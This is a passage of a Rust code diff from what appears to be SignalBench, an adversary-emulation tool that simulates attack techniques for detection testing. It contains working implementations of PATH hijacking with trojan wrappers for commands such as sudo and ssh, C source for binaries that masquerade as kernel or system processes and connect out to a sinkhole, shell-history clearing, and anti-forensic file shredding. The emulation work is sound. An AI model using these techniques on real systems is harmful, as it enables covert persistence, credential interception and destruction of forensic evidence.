-                artifacts: vec![backup_dir, clear_log, artifacts_json],
+                message: history_clear_message(total_files_modified, total_entries_removed, &clear_method, &backup_dir),
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -1024,122 +966,24 @@ impl AttackTechnique for ClearBashHistory {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            use std::os::unix::fs::PermissionsExt;
-
             info!("=== Restoring Shell History Files ===");
-
-            // Find the backup directory and artifacts JSON
-            let _backup_dir = artifacts
-                .iter()
-                .find(|a| a.contains("history_backup_"))
-                .cloned();
-
-            let artifacts_json = artifacts
-                .iter()
-                .find(|a| a.contains("artifacts_") && a.ends_with(".json"))
-                .cloned();
-
-            if let Some(artifacts_path) = artifacts_json {
-                if Path::new(&artifacts_path).exists() {
-                    // Read artifacts to get restoration information
-                    match fs::read_to_string(&artifacts_path) {
-                        Ok(content) => {
-                            if let Ok(artifacts_data) =
-                                serde_json::from_str::<serde_json::Value>(&content)
-                            {
-                                if let Some(files) = artifacts_data["files_modified"].as_array() {
-                                    info!("Restoring {} history files from backup...", files.len());
-
-                                    let mut restored_count = 0;
-                                    let mut failed_count = 0;
-
-                                    for file_info in files {
-                                        let original_path =
-                                            file_info["path"].as_str().unwrap_or("");
-                                        let backup_path =
-                                            file_info["backup_path"].as_str().unwrap_or("");
-                                        let perms_str =
-                                            file_info["permissions"].as_str().unwrap_or("600");
-
-                                        if original_path.is_empty() || backup_path.is_empty() {
-                                            continue;
-                                        }
-
-                                        if !Path::new(backup_path).exists() {
-                                            warn!("Backup file not found: {backup_path}");
-                                            failed_count += 1;
-                                            continue;
-                                        }
-
-                                        // Restore the file
-                                        match fs::copy(backup_path, original_path) {
-                                            Ok(_) => {
-                                                info!("  [OK] Restored: {original_path}");
-
-                                                // Restore original permissions
-                                                if let Ok(perms_mode) =
-                                                    u32::from_str_radix(perms_str, 8)
-                                                {
-                                                    let _ = fs::set_permissions(
-                                                        original_path,
-                                                        fs::Permissions::from_mode(perms_mode),
-                                                    );
-                                                    info!("    Permissions set to: {perms_str}");
-                                                }
-
-                                                // Verify restoration
-                                                if let Ok(metadata) = fs::metadata(original_path) {
-                                                    let current_perms =
-                                                        metadata.permissions().mode();
-                                                    info!("    Verification: file exists, mode: {current_perms:o}");
-                                                }
-
-                                                restored_count += 1;
-                                            }
-                                            Err(e) => {
-                                                warn!("  [FAIL] Failed to restore {original_path}: {e}");
-                                                failed_count += 1;
-                                            }
-                                        }
-                                    }
-
-                                    info!("\n=== Restoration Summary ===");
-                                    info!("Files restored: {restored_count}");
-                                    info!("Files failed: {failed_count}");
-                                }
-                            }
-                        }
-                        Err(e) => {
-                            warn!("Failed to read artifacts JSON: {e}");
-                        }
-                    }
+            // A history file not put back is an Err, and the backups stay
+            // (val110 G-1 audit: "[FAIL]", then Ok and the backups deleted).
+            let list = artifacts.iter().find(|a| a.contains("history_artifacts_") && a.ends_with(".json"));
+            if let Some(list) = list {
+                if let Err(e) = restore_histories(list) {
+                    warn!("Keeping the history backups: {e}");
+                    return Err(e);
                 }
             }
-
-            // Remove backup directory and all artifacts
-            for artifact in artifacts {
-                let artifact_path = Path::new(artifact);
-
-                if artifact_path.exists() {
-                    if artifact_path.is_dir() {
-                        match fs::remove_dir_all(artifact) {
-                            Ok(_) => info!("Removed backup directory: {artifact}"),
-                            Err(e) => warn!("Failed to remove directory {artifact}: {e}"),
-                        }
-                    } else {
-                        match fs::remove_file(artifact) {
-                            Ok(_) => info!("Removed artifact: {artifact}"),
-                            Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                        }
-                    }
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("=== Shell History Restoration Complete ===");
             Ok(())
         })
     }
 }
+
+const HIJACK_DIR: &str = "/tmp/signalbench_path_hijack";
 
 pub struct ModifyEnvironmentVariable {}
 
@@ -1154,9 +998,9 @@ impl AttackTechnique for ModifyEnvironmentVariable {
             parameters: vec![
                 TechniqueParameter {
                     name: "hijack_directory".to_string(),
-                    description: "Directory to store trojan binaries".to_string(),
+                    description: "Directory to store trojan binaries. Default: a new private directory, /tmp/signalbench_path_hijack_<random>. A directory you name is created (0700), or, if it exists, must be yours and not writable by anyone else".to_string(),
                     required: false,
-                    default: Some("/tmp/signalbench_path_hijack".to_string()),
+                    default: Some(HIJACK_DIR.to_string()),
                 },
                 TechniqueParameter {
                     name: "intercept_log".to_string(),
@@ -1170,34 +1014,25 @@ impl AttackTechnique for ModifyEnvironmentVariable {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use std::os::unix::fs::PermissionsExt;
-            use tokio::process::Command;
-            use uuid::Uuid;
-
             // Generate unique session ID for this execution
             let session_id = Uuid::new_v4().to_string()[..8].to_string();
 
-            let hijack_dir = config
-                .parameters
-                .get("hijack_directory")
-                .unwrap_or(&"/tmp/signalbench_path_hijack".to_string())
-                .clone();
+            let requested_dir = param(config, "hijack_directory");
 
-            let intercept_log_base = config
-                .parameters
-                .get("intercept_log")
-                .unwrap_or(&"/tmp/signalbench_path_intercept".to_string())
-                .clone();
+            let intercept_log_base = param(config, "intercept_log")
+                .unwrap_or_else(|| "/tmp/signalbench_path_intercept".to_string());
 
             // Append session_id to log file name
             let intercept_log = format!("{intercept_log_base}_{session_id}.log");
 
             if dry_run {
+                let hijack_dir = requested_dir.unwrap_or_else(|| format!("{HIJACK_DIR}_<random>"));
                 info!("[DRY RUN] Would create trojan binaries in {hijack_dir} and hijack PATH");
                 info!("[DRY RUN] Session ID: {session_id}");
                 info!("[DRY RUN] Would create trojans for: ls, ps, whoami, sudo, ssh, curl, wget");
@@ -1212,9 +1047,11 @@ impl AttackTechnique for ModifyEnvironmentVariable {
                 });
             }
 
-            // Create the hijack directory
-            fs::create_dir_all(&hijack_dir)
-                .map_err(|e| format!("Failed to create hijack directory: {e}"))?;
+            // The directory goes first in this run's PATH: only this run may
+            // put a program in it (rc safety S3: a `date` another user had
+            // left in /tmp/signalbench_path_hijack ran as root).
+            let mut run = RunFiles::new();
+            let hijack_dir = run.dir(requested_dir.as_deref(), HIJACK_DIR)?;
             info!("Created trojan directory: {hijack_dir}");
             info!("Session ID: {session_id}");
 
@@ -1222,6 +1059,7 @@ impl AttackTechnique for ModifyEnvironmentVariable {
             let trojans = vec!["ls", "ps", "whoami", "sudo", "ssh", "curl", "wget"];
             let mut trojan_specs = Vec::new();
 
+            let mut skipped_trojans: Vec<String> = Vec::new();
             for cmd_name in &trojans {
                 // Find the real binary path
                 let which_output = Command::new("which")
@@ -1232,6 +1070,7 @@ impl AttackTechnique for ModifyEnvironmentVariable {
 
                 if !which_output.status.success() {
                     warn!("Could not find real binary for {cmd_name}, skipping");
+                    skipped_trojans.push(cmd_name.to_string());
                     continue;
                 }
 
@@ -1274,28 +1113,15 @@ exit $?
 "#
                 );
 
-                let mut trojan_file = File::create(&trojan_path)
+                run.script(&trojan_path, &trojan_script)
                     .map_err(|e| format!("Failed to create trojan {cmd_name}: {e}"))?;
-
-                trojan_file
-                    .write_all(trojan_script.as_bytes())
-                    .map_err(|e| format!("Failed to write trojan {cmd_name}: {e}"))?;
-
-                // Make the trojan executable
-                let metadata = fs::metadata(&trojan_path)
-                    .map_err(|e| format!("Failed to get metadata for {cmd_name}: {e}"))?;
-                let mut permissions = metadata.permissions();
-                permissions.set_mode(0o755);
-                fs::set_permissions(&trojan_path, permissions)
-                    .map_err(|e| format!("Failed to set permissions for {cmd_name}: {e}"))?;
 
                 created_trojans.push(trojan_path.clone());
                 info!("Created trojan binary: {trojan_path}");
             }
 
             // Initialise the intercept log with session information
-            let mut log_file = File::create(&intercept_log)
-                .map_err(|e| format!("Failed to create intercept log: {e}"))?;
+            let mut log_file = run.create(&intercept_log)?;
             writeln!(
                 log_file,
                 "=== SignalBench PATH Interception Log (GoCortex.io v1.5.13) ==="
@@ -1391,6 +1217,7 @@ exit $?
             match Command::new("/bin/sh")
                 .arg("-c")
                 .arg(&invoke_script)
+                .limit(Duration::from_secs(60))
                 .output()
                 .await
             {
@@ -1407,8 +1234,9 @@ exit $?
             info!("PATH hijacking executed - trojans intercepted commands via PATH={hijack_dir}:$PATH");
             info!("PATH hijacking telemetry generated:");
             info!(
-                "  - {} trojan binaries created (ls, ps, whoami, sudo, ssh, curl, wget)",
-                created_trojans.len()
+                "  - {} trojan binaries created ({})",
+                created_trojans.len(),
+                trojan_names_summary(&created_trojans, &skipped_trojans)
             );
             info!("  - PATH hijacking configured: {new_path}");
             info!("  - Enhanced logging: timestamp, user, PID, full arguments");
@@ -1417,17 +1245,15 @@ exit $?
             info!("  - Interception log: {intercept_log}");
 
             let trojan_count = created_trojans.len();
-            let mut all_artifacts = created_trojans;
-            all_artifacts.push(hijack_dir.clone());
-            all_artifacts.push(intercept_log.clone());
+            let trojan_summary = trojan_names_summary(&created_trojans, &skipped_trojans);
 
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
                 message: format!(
-                    "Successfully created {trojan_count} trojan binaries (ls, ps, whoami, sudo, ssh, curl, wget) for PATH hijacking. Session: {session_id}. Interception log: {intercept_log}"
+                    "Successfully created {trojan_count} trojan binaries ({trojan_summary}) for PATH hijacking. Session: {session_id}. Interception log: {intercept_log}"
                 ),
-                artifacts: all_artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -1435,25 +1261,95 @@ exit $?
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                let artifact_path = Path::new(artifact);
-
-                if artifact_path.is_dir() {
-                    match fs::remove_dir_all(artifact) {
-                        Ok(_) => info!("Removed trojan directory: {artifact}"),
-                        Err(e) => warn!("Failed to remove directory {artifact}: {e}"),
-                    }
-                } else if artifact_path.exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
+
+/// The trojan names actually created, plus any skipped (val110 PE-09: the
+/// message always listed all seven).
+pub fn trojan_names_summary(created_paths: &[String], skipped: &[String]) -> String {
+    let names: Vec<&str> = created_paths
+        .iter()
+        .filter_map(|p| Path::new(p).file_name().and_then(|n| n.to_str()))
+        .collect();
+    let mut out = names.join(", ");
+    if !skipped.is_empty() {
+        out.push_str(&format!("; skipped, not installed: {}", skipped.join(", ")));
+    }
+    out
+}
+
+/// Whether `pid` shows as `name`: its comm, of which the kernel keeps 15
+/// bytes.  (`ps aux` prints the command line, where the renamed process is
+/// still /tmp/signalbench_masquerade_<random>/..., and the host's own
+/// systemd-journald is found whatever this run did.)
+fn shows_as(pid: u32, name: &str) -> bool {
+    let kept = &name.as_bytes()[..name.len().min(15)];
+    fs::read(format!("/proc/{pid}/comm")).is_ok_and(|comm| comm.strip_suffix(b"\n").unwrap_or(&comm) == kept)
+}
+
+/// The C source of one of T1036.003's binaries, which names itself
+/// `process_name`.  It extends the masquerade with two activities a real
+/// kernel worker, journald, or crond would not perform: writing to a
+/// user-path stage file and initiating a TCP SYN to a remote host. These
+/// break the invariants behavioural rules rely on (e.g. "kworker never opens
+/// a user-space socket") so detection has a signal beyond the spoofed ps name
+/// alone.
+fn masquerade_source(process_name: &str) -> String {
+    format!(
+        "#include <stdio.h>\n\
+        #include <stdlib.h>\n\
+        #include <unistd.h>\n\
+        #include <string.h>\n\
+        #include <fcntl.h>\n\
+        #include <sys/prctl.h>\n\
+        #include <sys/socket.h>\n\
+        #include <netinet/in.h>\n\
+        #include <arpa/inet.h>\n\
+        \n\
+        int main(int argc, char **argv) {{\n\
+            prctl(PR_SET_NAME, \"{process_name}\", 0, 0, 0);\n\
+            \n\
+            if (argc > 1) {{\n\
+                int fd = open(argv[1], O_WRONLY | O_CREAT | O_TRUNC, 0644);\n\
+                if (fd >= 0) {{\n\
+                    const char *msg = \"{process_name}:stage\\n\";\n\
+                    ssize_t n = write(fd, msg, strlen(msg));\n\
+                    (void)n;\n\
+                    close(fd);\n\
+                }}\n\
+            }}\n\
+            \n\
+            if (argc > 2) {{\n\
+                int s = socket(AF_INET, SOCK_STREAM, 0);\n\
+                if (s >= 0) {{\n\
+                    int flags = fcntl(s, F_GETFL, 0);\n\
+                    fcntl(s, F_SETFL, flags | O_NONBLOCK);\n\
+                    struct sockaddr_in addr;\n\
+                    memset(&addr, 0, sizeof(addr));\n\
+                    addr.sin_family = AF_INET;\n\
+                    addr.sin_port = htons(80);\n\
+                    if (inet_aton(argv[2], &addr.sin_addr) != 0) {{\n\
+                        connect(s, (struct sockaddr *)&addr, sizeof(addr));\n\
+                    }}\n\
+                    close(s);\n\
+                }}\n\
+            }}\n\
+            \n\
+            sleep(10);\n\
+            return 0;\n\
+        }}\n"
+    )
+}
+
+/// gcc's arguments for it.  gnu99, not c99: glibc hides inet_aton from a
+/// strict c99 program, and since gcc 14 (Debian 13, RHEL 10) a function
+/// nobody declared is an error, not a warning.
+fn masquerade_gcc<'a>(source: &'a str, binary: &'a str) -> [&'a str; 4] {
+    [source, "-o", binary, "-std=gnu99"]
+}
+
 pub struct MasqueradingAsCrond {}
 
 #[async_trait]
@@ -1476,15 +1372,14 @@ impl AttackTechnique for MasqueradingAsCrond {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, _config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use tokio::process::Command;
-
             let id = Uuid::new_v4().simple().to_string();
-            let work_dir = format!("/tmp/signalbench_masquerade_{id}");
+            const WORK_DIR: &str = "/tmp/signalbench_masquerade";
 
             if dry_run {
                 info!("[DRY RUN] Would compile REAL C binaries with process name spoofing:");
@@ -1497,72 +1392,18 @@ impl AttackTechnique for MasqueradingAsCrond {
                     success: true,
                     message: "DRY RUN: Would compile and execute REAL masquerading binaries"
                         .to_string(),
-                    artifacts: vec![work_dir],
+                    artifacts: vec![format!("{WORK_DIR}_<random>")],
                     cleanup_required: false,
                 });
             }
 
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, WORK_DIR)?;
             info!("Creating process masquerading binaries in {work_dir}");
 
-            fs::create_dir_all(&work_dir)
-                .map_err(|e| format!("Failed to create work directory: {e}"))?;
-
-            let mut artifacts = vec![work_dir.clone()];
             let mut binaries_created = Vec::new();
             let mut running_pids = Vec::new();
-
-            // The C source below extends the masquerade with two activities a
-            // real kernel worker, journald, or crond would not perform: writing
-            // to a user-path stage file and initiating a TCP SYN to a remote
-            // host. These break the invariants behavioural rules rely on (e.g.
-            // "kworker never opens a user-space socket") so detection has a
-            // signal beyond the spoofed ps name alone.
-            let c_source_template = |process_name: &str| -> String {
-                format!(
-                    "#include <stdio.h>\n\
-                    #include <stdlib.h>\n\
-                    #include <unistd.h>\n\
-                    #include <string.h>\n\
-                    #include <fcntl.h>\n\
-                    #include <sys/prctl.h>\n\
-                    #include <sys/socket.h>\n\
-                    #include <netinet/in.h>\n\
-                    #include <arpa/inet.h>\n\
-                    \n\
-                    int main(int argc, char **argv) {{\n\
-                        prctl(PR_SET_NAME, \"{process_name}\", 0, 0, 0);\n\
-                        \n\
-                        if (argc > 1) {{\n\
-                            int fd = open(argv[1], O_WRONLY | O_CREAT | O_TRUNC, 0644);\n\
-                            if (fd >= 0) {{\n\
-                                const char *msg = \"{process_name}:stage\\n\";\n\
-                                ssize_t n = write(fd, msg, strlen(msg));\n\
-                                (void)n;\n\
-                                close(fd);\n\
-                            }}\n\
-                        }}\n\
-                        \n\
-                        if (argc > 2) {{\n\
-                            int s = socket(AF_INET, SOCK_STREAM, 0);\n\
-                            if (s >= 0) {{\n\
-                                int flags = fcntl(s, F_GETFL, 0);\n\
-                                fcntl(s, F_SETFL, flags | O_NONBLOCK);\n\
-                                struct sockaddr_in addr;\n\
-                                memset(&addr, 0, sizeof(addr));\n\
-                                addr.sin_family = AF_INET;\n\
-                                addr.sin_port = htons(80);\n\
-                                if (inet_aton(argv[2], &addr.sin_addr) != 0) {{\n\
-                                    connect(s, (struct sockaddr *)&addr, sizeof(addr));\n\
-                                }}\n\
-                                close(s);\n\
-                            }}\n\
-                        }}\n\
-                        \n\
-                        sleep(10);\n\
-                        return 0;\n\
-                    }}\n"
-                )
-            };
+            let mut renamed: Vec<(u32, &str)> = Vec::new();
 
             let binaries = vec![
                 ("[kworker/0:0]", "kworker"),
@@ -1577,19 +1418,19 @@ impl AttackTechnique for MasqueradingAsCrond {
 
             let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
 
+            // All compiled first: an error here has started nothing.
+            let mut compiled = Vec::new();
             for (spoof_name, safe_filename) in &binaries {
                 let source_file = format!("{work_dir}/{safe_filename}.c");
                 let binary_file = format!("{work_dir}/{safe_filename}");
                 let stage_file = format!("{work_dir}/.stage-{safe_filename}");
 
-                let source_code = c_source_template(spoof_name);
-                fs::write(&source_file, source_code.as_bytes())
+                run.write(&source_file, masquerade_source(spoof_name).as_bytes())
                     .map_err(|e| format!("Failed to write C source for {spoof_name}: {e}"))?;
-                artifacts.push(source_file.clone());
 
                 info!("Compiling {spoof_name} binary with gcc");
                 let compile_output = Command::new("gcc")
-                    .args([&source_file, "-o", &binary_file, "-std=c99"])
+                    .args(masquerade_gcc(&source_file, &binary_file))
                     .output()
                     .await
                     .map_err(|e| format!("Failed to compile {spoof_name}: {e}"))?;
@@ -1598,59 +1439,63 @@ impl AttackTechnique for MasqueradingAsCrond {
                     let stderr = String::from_utf8_lossy(&compile_output.stderr);
                     return Err(format!("Compilation failed for {spoof_name}: {stderr}"));
                 }
+                compiled.push((*spoof_name, *safe_filename, binary_file, stage_file));
+            }
 
-                artifacts.push(binary_file.clone());
-                artifacts.push(stage_file.clone());
-                binaries_created.push(format!("{safe_filename} -> {spoof_name}"));
-
+            // Then started; each ends by itself after 10 s, and nothing from
+            // here on is an error, so cleanup always stops them.
+            for (spoof_name, safe_filename, binary_file, stage_file) in &compiled {
                 info!(
                     "Executing masquerading binary: {safe_filename} (will appear as {spoof_name})"
                 );
-                let child = Command::new(&binary_file)
-                    .arg(&stage_file)
+                let started = Command::new(binary_file)
+                    .arg(stage_file)
                     .arg(&sinkhole_ip)
                     .spawn()
-                    .map_err(|e| format!("Failed to execute {spoof_name}: {e}"))?;
+                    .map(|child| child.id());
+                match started {
+                    Ok(Some(pid)) => {
+                        running_pids.push(pid);
+                        renamed.push((pid, *spoof_name));
+                        binaries_created.push(format!("{safe_filename} -> {spoof_name}"));
+                        info!(
+                            "[OK] Binary running with PID {pid}, spoofing as {spoof_name}, stage {stage_file}, connect {sinkhole_ip}:80"
+                        );
+                    }
+                    Ok(None) => warn!("{spoof_name} ended at once"),
+                    Err(e) => warn!("Failed to execute {spoof_name}: {e}"),
+                }
 
-                let pid = child.id().ok_or("Failed to get PID")?;
-                running_pids.push(pid);
-                artifacts.push(format!("pid_{pid}"));
-
-                info!(
-                    "[OK] Binary running with PID {pid}, spoofing as {spoof_name}, stage {stage_file}, connect {sinkhole_ip}:80"
-                );
-
-                tokio::time::sleep(tokio::time::Duration::from_millis(500)).await;
+                tokio::time::sleep(Duration::from_millis(500)).await;
             }
 
-            info!("Verifying process masquerading in ps output");
-            let ps_output = Command::new("ps")
-                .args(["aux"])
-                .output()
-                .await
-                .map_err(|e| format!("Failed to run ps: {e}"))?;
-
-            let ps_text = String::from_utf8_lossy(&ps_output.stdout);
+            info!("Verifying process masquerading");
+            // As an analyst would look; what counts is each one's comm
+            if let Err(e) = Command::new("ps").args(["aux"]).output().await {
+                warn!("Failed to run ps: {e}");
+            }
             let mut verified_count = 0;
-
-            for (spoof_name, _) in &binaries {
-                if ps_text.contains(spoof_name) {
-                    info!("[OK] Verified: '{spoof_name}' appears in ps output");
+            for (pid, spoof_name) in &renamed {
+                if shows_as(*pid, spoof_name) {
+                    info!("[OK] Verified: PID {pid} shows as '{spoof_name}'");
                     verified_count += 1;
                 } else {
-                    warn!("[WARN] Warning: '{spoof_name}' not found in ps output");
+                    warn!("[WARN] Warning: PID {pid} does not show as '{spoof_name}'");
                 }
             }
 
             info!(
-                "Masquerading complete: {} binaries running, {} verified in ps",
+                "Masquerading complete: {} binaries running, {} verified by their process name",
                 running_pids.len(),
                 verified_count
             );
 
+            let mut artifacts: Vec<String> =
+                running_pids.iter().map(|pid| format!("pid_{pid}")).collect();
+            artifacts.extend(run.finish());
             Ok(SimulationResult {
                 technique_id: self.info().id,
-                success: true,
+                success: !binaries_created.is_empty(),
                 message: format!("Successfully created and executed {} masquerading binaries ({} verified): {} (session: {})", binaries_created.len(), verified_count, binaries_created.join(", "), id),
                 artifacts,
                 cleanup_required: true,
@@ -1660,34 +1505,20 @@ impl AttackTechnique for MasqueradingAsCrond {
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            use tokio::process::Command;
-
-            for artifact in artifacts {
-                if artifact.starts_with("pid_") {
-                    let pid_str = artifact.trim_start_matches("pid_");
-                    if let Ok(pid) = pid_str.parse::<u32>() {
-                        info!("Terminating masquerading process PID {pid}");
-                        Command::new("kill")
-                            .args(["-9", &pid.to_string()])
-                            .output()
-                            .await
-                            .ok();
-
-                        tokio::time::sleep(tokio::time::Duration::from_millis(100)).await;
-                    }
-                } else if Path::new(artifact).is_dir() {
-                    match fs::remove_dir_all(artifact) {
-                        Ok(_) => info!("Removed masquerading directory: {artifact}"),
-                        Err(e) => warn!("Failed to remove directory {artifact}: {e}"),
-                    }
-                } else if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
+            let (pids, files): (Vec<String>, Vec<String>) =
+                artifacts.iter().cloned().partition(|a| a.starts_with("pid_"));
+            let work_dir = files.iter().find(|a| Path::new(a).is_dir());
+            for pid in pids.iter().filter_map(|a| a.trim_start_matches("pid_").parse::<u32>().ok()) {
+                // Only while it is still the binary this run made: they end
+                // after 10 s, and the pid may be anybody's by now.
+                if !work_dir.is_some_and(|dir| still_ours(pid, dir)) {
+                    continue;
                 }
+                info!("Terminating masquerading process PID {pid}");
+                Command::new("kill").args(["-9", &pid.to_string()]).output().await.ok();
+                tokio::time::sleep(Duration::from_millis(100)).await;
             }
-            Ok(())
+            remove_artifacts(&files)
         })
     }
 }
@@ -1700,7 +1531,7 @@ impl AttackTechnique for FileDeletion {
         Technique {
             id: "T1070.004".to_string(),
             name: "File Deletion".to_string(),
-            description: "Creates test files in /tmp/signalbench_deletion_test/, backs them up to /tmp/signalbench_deletion_backup/ BEFORE deletion, then demonstrates multiple secure deletion methods including shred -uvz -n 3 (3 overwrite passes), rm -f, and wipe (if available). Simulates log tampering by creating and deleting entries in test log files. Demonstrates anti-forensics metadata clearing techniques. FULLY REVERSIBLE with complete restoration from backups and cleanup of all test files.".to_string(),
+            description: "Creates test files in a private /tmp/signalbench_deletion_test_<random>/, backs them up to /tmp/signalbench_deletion_backup_<random>/ BEFORE deletion, then demonstrates multiple secure deletion methods including shred -uvz -n 3 (3 overwrite passes), rm -f, and wipe (if available). Simulates log tampering by creating and deleting entries in test log files. Demonstrates anti-forensics metadata clearing techniques. FULLY REVERSIBLE with complete restoration from backups and cleanup of all test files.".to_string(),
             category: "defense_evasion".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -1727,13 +1558,12 @@ impl AttackTechnique for FileDeletion {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use tokio::process::Command;
-
             let test_files_count = config
                 .parameters
                 .get("test_files_count")
@@ -1757,45 +1587,43 @@ impl AttackTechnique for FileDeletion {
                 == "true";
 
             let session_id = Uuid::new_v4().to_string().replace("-", "");
-            let test_dir = format!("/tmp/signalbench_deletion_test_{session_id}");
-            let backup_dir = format!("/tmp/signalbench_deletion_backup_{session_id}");
-            let log_file = format!("/tmp/signalbench_deletion_{session_id}.log");
+            const TEST_DIR: &str = "/tmp/signalbench_deletion_test";
+            const BACKUP_DIR: &str = "/tmp/signalbench_deletion_backup";
+            let default_log = format!("/tmp/signalbench_deletion_{session_id}.log");
 
             if dry_run {
                 info!("[DRY RUN] Would demonstrate file deletion techniques:");
                 info!("[DRY RUN]   Test files: {test_files_count}");
                 info!("[DRY RUN]   Use shred: {use_shred}");
                 info!("[DRY RUN]   Log tampering: {simulate_log_tampering}");
-                info!("[DRY RUN]   Test directory: {test_dir}");
-                info!("[DRY RUN]   Backup directory: {backup_dir}");
+                info!("[DRY RUN]   Test directory: {TEST_DIR}_<random>");
+                info!("[DRY RUN]   Backup directory: {BACKUP_DIR}_<random>");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
                     message: "DRY RUN: Would demonstrate secure file deletion with shred, rm, and log tampering".to_string(),
-                    artifacts: vec![test_dir, backup_dir, log_file],
+                    artifacts: vec![
+                        format!("{TEST_DIR}_<random>"),
+                        format!("{BACKUP_DIR}_<random>"),
+                        default_log,
+                    ],
                     cleanup_required: false,
                 });
             }
 
             info!("Starting file deletion demonstration (Session: {session_id})...");
 
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // Two private directories; what is made in them needs no further
+            // care, nobody else can reach it.
+            let mut run = RunFiles::new();
+            let test_dir = run.dir(None, TEST_DIR)?;
+            let backup_dir = run.dir(None, BACKUP_DIR)?;
+            let (_, mut log) = run.log(None, &default_log)?;
 
             writeln!(log, "=== SignalBench File Deletion Demonstration ===").unwrap();
             writeln!(log, "Session ID: {session_id}").unwrap();
             writeln!(log, "Timestamp: {}", chrono::Local::now()).unwrap();
             writeln!(log).unwrap();
-
-            let artifacts = vec![test_dir.clone(), backup_dir.clone(), log_file.clone()];
-
-            // Create test directory and backup directory
-            info!("Creating test directory: {test_dir}");
-            fs::create_dir_all(&test_dir)
-                .map_err(|e| format!("Failed to create test directory: {e}"))?;
-
-            fs::create_dir_all(&backup_dir)
-                .map_err(|e| format!("Failed to create backup directory: {e}"))?;
 
             // Phase 1: Create test files with sensitive-looking names
             info!("Phase 1: Creating {test_files_count} test files...");
@@ -2036,7 +1864,7 @@ impl AttackTechnique for FileDeletion {
                 writeln!(log, "=== Phase 4: Log Tampering Simulation ===").unwrap();
 
                 let fake_log_dir = format!("{test_dir}/fake_logs");
-                fs::create_dir_all(&fake_log_dir)
+                fs::create_dir(&fake_log_dir)
                     .map_err(|e| format!("Failed to create fake log directory: {e}"))?;
 
                 // Create fake log files
@@ -2122,7 +1950,7 @@ impl AttackTechnique for FileDeletion {
                     deletion_results.len(),
                     created_files.len()
                 ),
-                artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -2133,7 +1961,7 @@ impl AttackTechnique for FileDeletion {
             info!("Starting file deletion technique cleanup...");
 
             // Restore backed up files before cleanup (demonstration of reversibility)
-            let backup_dir = artifacts.iter().find(|a| a.contains("backup"));
+            let backup_dir = artifacts.iter().find(|a| a.contains("deletion_backup"));
             let test_dir = artifacts.iter().find(|a| a.contains("deletion_test"));
 
             if let (Some(backup), Some(test)) = (backup_dir, test_dir) {
@@ -2153,23 +1981,7 @@ impl AttackTechnique for FileDeletion {
                 }
             }
 
-            // Remove all artifacts
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if Path::new(artifact).is_dir() {
-                        match fs::remove_dir_all(artifact) {
-                            Ok(_) => info!("Removed directory: {artifact}"),
-                            Err(e) => warn!("Failed to remove directory {artifact}: {e}"),
-                        }
-                    } else {
-                        match fs::remove_file(artifact) {
-                            Ok(_) => info!("Removed file: {artifact}"),
-                            Err(e) => warn!("Failed to remove file {artifact}: {e}"),
-                        }
-                    }
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("File deletion technique cleanup complete");
             Ok(())
         })
@@ -2183,7 +1995,22 @@ impl AttackTechnique for FileDeletion {
 // system processes to evade detection. Based on ttp-bench patterns.
 
 use log::debug;
-use tokio::process::Command;
+
+/// The name a process can take: the first 15 bytes of `target` (the
+/// kernel's comm), and nothing a shell's single quotes would not hold.
+fn masquerade_name(target: &str) -> Result<String, String> {
+    if target.is_empty() || target.chars().any(|c| c.is_control() || c == '\'') {
+        return Err("target_name must be a process name with no quote or control character".to_string());
+    }
+    let mut name = String::new();
+    for c in target.chars() {
+        if name.len() + c.len_utf8() > 15 {
+            break;
+        }
+        name.push(c);
+    }
+    Ok(name)
+}
 
 pub struct ProcessMasquerading {}
 
@@ -2221,22 +2048,21 @@ impl AttackTechnique for ProcessMasquerading {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_masquerade.log".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_masquerade.log";
+            let requested_log = param(config, "log_file");
 
             let target_name = config
                 .parameters
